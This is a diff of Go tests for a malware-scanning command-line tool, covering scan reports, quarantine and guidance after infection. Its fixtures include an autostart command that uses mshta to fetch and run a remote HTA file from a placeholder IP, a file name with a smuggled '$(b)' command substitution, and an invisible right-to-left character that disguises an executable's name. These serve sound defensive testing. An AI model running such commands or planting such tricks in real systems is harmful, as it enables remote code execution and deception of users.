@@ -7,6 +7,7 @@ import (
 	"io/fs"
 	"os"
 	"path/filepath"
+	"runtime"
 	"strings"
 	"testing"
 	"time"
@@ -53,7 +54,7 @@ func TestGuardScan(t *testing.T) {
 
 	token := "ghp_" + strings.Repeat("a1B2", 9)
 	clam := guard.Scan{By: "ClamAV", Looked: true}
-	malware := guard.Program{File: "/home/sara/Downloads/invoice\u202efdp.exe", Name: "invoice\u202efdp.exe", Scan: guard.Scan{By: "ClamAV", Looked: true, Found: true,
+	malware := guard.Program{File: "/home/sara/Downloads/invoice\u202efdp.exe", Name: "invoice\u202efdp.exe", SHA256: "ab", Scan: guard.Scan{By: "ClamAV", Looked: true, Found: true,
 		Threats: []guard.Threat{{Name: "Win.Infostealer.Lumma-1", Family: &handbook.Family{ID: "malware/stealer/lumma-stealer", Title: "Lumma Stealer", About: "Steals passwords."}}}}}
 	tool := guard.Program{File: "/home/sara/Downloads/tool.exe", Name: "tool.exe", Scan: clam, Warnings: []guard.Warning{{ID: "unsigned-download", Title: "Nobody signed this download", Why: "x"}}}
 	start := guard.Start{Name: "Update", Command: "mshta https://203.0.113.24/a.hta --token=" + token, From: "HKCU"}
@@ -74,10 +75,16 @@ func TestGuardScan(t *testing.T) {
 	code, out, errOut := run("--scan")
 	hasAll(t, "a quick scan", code, exitProblem, out, "Starts by itself  14 programs, 1 to look at\n", "Downloads         366 files, 1 with malware, 1 to look at, 5 not scanned\n",
 		"ClamAV warns about 1 file.", "! Lumma Stealer is in your downloads\n     /home/sara/Downloads/invoice?fdp.exe\n     Win.Infostealer.Lumma-1, which is Lumma Stealer: Steals passwords.",
-		`oopsdex guard --quarantine "/home/sara/Downloads/invoice?fdp.exe"`, "! Update starts by itself from an unusual place", "Started by HKCU", "Strange.",
+		"1. Don't open it. Move it into the quarantine", "The name of this file has hidden signs", `oopsdex guard --quarantine "the new path"`,
+		"If you opened invoice?fdp.exe already, this shows what to do now, step by step:\n     oopsdex guard --opened stealer\n", "! Update starts by itself from an unusual place", "Started by HKCU", "Strange.",
 		"Nobody signed 1 program from the internet", "free.theme 0.0.1 (VS Code)", "Nobody knows whether there is malware here:\n   Starts by itself: these need an administrator.\n     HKLM\n   Downloads, 5 files or folders: This is only in the cloud.\n     /a\n     /b\n     /c?\n     and 2 more\n",
 		"Oopsdex also left these out:\n   Downloads, 1 file or folder: This only leads", "It left out 1 finding that you know.", "Oopsdex didn't start or change any file, and sent nothing.")
 	hasAll(t, "while it waits", code, exitProblem, errOut, "This can take some minutes. Ctrl+C stops it.")
+	for _, wrong := range []string{"What to do after", "--protection"} { // nobody knows that somebody opened it, and there is an antivirus program
+		if strings.Contains(out, wrong) {
+			t.Errorf("%q shouldn't be in:\n%s", wrong, out)
+		}
+	}
 	if asked != "" || strings.Contains(out, "a1B2a1B2") || strings.Contains(out, "\u202e") {
 		t.Errorf("asked about %q, with a secret or an invisible sign:\n%s", asked, out)
 	}
@@ -86,6 +93,7 @@ func TestGuardScan(t *testing.T) {
 	var got jsonScan
 	if err := json.Unmarshal([]byte(out), &got); err != nil || code != exitProblem || errOut != "" || asked != "/a folder" || got.Result != "malware" || got.Total != 380 || got.NotScanned != 5 ||
 		len(got.Findings) != 3 || got.Findings[0].Program.Antivirus.Threats[0].Family.Title != "Lumma Stealer" || got.Findings[1].Program != nil || len(got.Findings[1].Reasons) != 1 || !got.Findings[2].Weak ||
+		len(got.Opened) != 1 || got.Findings[0].Opened != got.Opened[0].ID || got.Findings[0].Ran || got.Findings[0].Program.Opened != nil || !got.Findings[1].Ran || got.Findings[1].Opened != "" || got.GetAntivirus != nil ||
 		!got.Parts[1].LeftOut[0].Open || got.Parts[1].LeftOut[1].Open || strings.Contains(out, "a1B2a1B2") {
 		t.Errorf("--json: %d %v %q\n%s", code, err, errOut, out)
 	}
@@ -104,8 +112,32 @@ func TestGuardScan(t *testing.T) {
 			t.Errorf("nobody can promise this: %s", out)
 		}
 	}
-	if list, err := guard.OpenHistory(data).List(); err != nil || len(list) != 5 || list[4].Result != guard.Malware || list[4].Findings != 3 {
+	report.NoAntivirus = true
+	report.Parts = append(report.Parts, report.Parts[0])
+	code, out, _ = run("--scan", "/x")
+	hasAll(t, "no antivirus program", code, exitProblem, out, "No antivirus program looked at 6 files", "What to do:\n     ClamAV isn't installed.\n", "     oopsdex guard --protection antivirus\n")
+	if strings.Contains(out, "/x/a") || strings.Count(out, "ClamAV isn't installed.") != 1 {
+		t.Errorf("it says the same thing for every part:\n%s", out)
+	}
+	_, out, _ = run("--scan", "/x", "--json")
+	if got = (jsonScan{}); json.Unmarshal([]byte(out), &got) != nil || got.Opened == nil || (got.GetAntivirus == nil) != (guard.AntivirusGuide([]handbook.Guide{{ID: "guides/linux/antivirus"}, {ID: "guides/windows/antivirus"}, {ID: "guides/macos/antivirus"}}) == nil) {
+		t.Errorf("--json without an antivirus program:\n%s", out)
+	}
+	if list, err := guard.OpenHistory(data).List(); err != nil || len(list) != 7 || list[6].Result != guard.Malware || list[6].Findings != 3 {
 		t.Errorf("the history: %v %+v", err, list)
+	}
+
+	// Malware that runs: nobody has to ask whether somebody opened it.
+	running := guard.Program{File: "/home/sara/a $(b)", Name: "a $(b)", SHA256: "ab", Scan: guard.Scan{By: "ClamAV", Looked: true, Found: true, Threats: []guard.Threat{{Name: "Win.Coinminer.Generic-7151250-0"}}}}
+	report = guard.Report{Antivirus: "ClamAV", Parts: []guard.Part{{ID: guard.PartRunning, Total: 2, Done: 2, Ready: true, Malware: 1}},
+		Findings: []guard.Found{{Parts: []guard.PartID{guard.PartRunning}, Program: &running}, {Parts: []guard.PartID{guard.PartDownloads}, Program: &malware}}}
+	code, out, _ = run("--scan")
+	hasAll(t, "it runs", code, exitProblem, out, "Somebody opened a $(b) already: it runs, or it starts by itself. The steps for that are at the end.", "What to do after a miner ran", "oopsdex guard --opened stealer\n")
+	if runtime.GOOS != "windows" && !strings.Contains(out, "oopsdex guard --quarantine '/home/sara/a $(b)'\n") {
+		t.Errorf("a terminal would read the name as a command:\n%s", out)
+	}
+	if strings.Contains(out, "--opened miner") {
+		t.Errorf("the steps are there already, so no command for them is needed:\n%s", out)
 	}
 
 	problem = fs.ErrNotExist
@@ -159,7 +191,7 @@ func TestGuardQuarantine(t *testing.T) {
 		t.Fatal("it moved the file without a yes")
 	}
 	code, out, _ = run("--quarantine", file, "--yes")
-	hasAll(t, "move", code, exitOK, out, "setup.exe is in the quarantine now", "Did you open it before?", "oopsdex guard --restore ")
+	hasAll(t, "move", code, exitOK, out, "setup.exe is in the quarantine now", "Did you open it already?", "oopsdex guard --opened stealer\n", "oopsdex guard --restore ")
 	if _, err := os.Stat(file); err == nil {
 		t.Error("the file is still there")
 	}
